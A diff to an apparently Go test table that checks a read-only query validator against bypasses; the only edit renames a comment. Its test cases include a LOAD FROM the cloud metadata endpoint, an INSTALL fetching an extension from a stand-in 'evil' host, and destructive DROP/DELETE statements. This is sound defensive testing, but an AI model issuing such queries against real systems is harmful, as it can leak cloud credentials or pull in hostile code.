@@ -26,7 +26,7 @@ var readOnlyBypasses = []struct {
 	{"set without return", "MATCH (a:Asset) SET a.score = 100", CodeNotReadOnly, "SET"},
 	{"drop table", "DROP TABLE Asset", CodeNotReadOnly, "DROP"},
 	{"delete rel", "MATCH ()-[r]->() DELETE r", CodeNotReadOnly, "DELETE"},
-	// EngineDB IO and DDL statements a write-keyword denylist misses.
+	// Dialect IO and DDL statements a write-keyword denylist misses.
 	{"load from url", "LOAD FROM 'http://169.254.169.254/latest/meta-data/' RETURN *", CodeNotReadOnly, "LOAD"},
 	{"install extension", "INSTALL httpfs FROM 'http://evil/'", CodeNotReadOnly, "INSTALL"},
 	{"force install", "FORCE INSTALL httpfs", CodeNotReadOnly, "INSTALL"},
